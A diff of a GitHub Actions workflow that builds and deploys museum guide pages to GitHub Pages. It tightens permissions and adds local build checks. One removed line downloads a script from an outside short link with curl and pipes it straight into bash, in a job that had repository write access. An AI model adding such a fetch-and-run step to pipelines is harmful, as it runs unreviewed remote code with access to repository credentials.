@@ -1,14 +1,73 @@
-name: Deploy
-on: {push: {branches: [main]}, workflow_dispatch:}
-permissions: {contents: write, pages: write, id-token: write}
+name: Deploy museum mobile cards
+
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+
+permissions:
+  contents: read
+  pages: write
+  id-token: write
+
+concurrency:
+  group: museum-pages
+  cancel-in-progress: false
+
 jobs:
-  d:
+  deploy:
     runs-on: ubuntu-latest
-    environment: github-pages
+    environment:
+      name: github-pages
+      url: ${{ steps.deployment.outputs.page_url }}
     steps:
       - uses: actions/checkout@v4
-      - run: curl -fL 'https://aka.doubaocdn.com/s/8ltcWruH9A' -o diagnose.sh && bash diagnose.sh
-      - uses: actions/configure-pages@v5
-      - uses: actions/upload-pages-artifact@v3
-        with: {path: site}
-      - uses: actions/deploy-pages@v4
+
+      - name: Set up Python
+        uses: actions/setup-python@v5
+        with:
+          python-version: '3.12'
+
+      - name: Build optimized site from repository sources
+        shell: bash
+        run: |
+          set -euo pipefail
+          python3 -m pip install --quiet pillow
+          python3 build_site.py
+          cp index.html site/index.html
+
+          test -s site/shenyang-museum.html
+          test -s site/shenyang-palace.html
+          test -s site/liaoning-museum.html
+          test -s site/index.html
+          test -d site/assets/museum
+          test -d site/assets/palace
+          test -d site/assets/liaobo
+          test "$(find site/assets/museum -type f -name '*.webp' | wc -l)" -ge 12
+          test "$(find site/assets/palace -type f -name '*.webp' | wc -l)" -ge 16
+          test "$(find site/assets/liaobo -type f -name '*.webp' | wc -l)" -ge 20
+
+          grep -q 'back-home-fab' site/shenyang-museum.html
+          grep -q 'back-home-fab' site/shenyang-palace.html
+          grep -q 'back-home-fab' site/liaoning-museum.html
+          grep -q '建议尽早看' site/shenyang-museum.html
+          grep -q '吴哥' site/liaoning-museum.html
+          grep -q '必看主线' site/liaoning-museum.html
+          grep -q '古代辽宁' site/liaoning-museum.html
+          grep -q '书画' site/liaoning-museum.html
+          grep -q '辽宁省博物馆' site/index.html
+          grep -q 'liaoning-museum.html' site/index.html
+
+      - name: Configure GitHub Pages
+        uses: actions/configure-pages@v5
+        with:
+          enable: true
+
+      - name: Upload Pages artifact
+        uses: actions/upload-pages-artifact@v3
+        with:
+          path: site
+
+      - name: Deploy to GitHub Pages
+        id: deployment
+        uses: actions/deploy-pages@v4
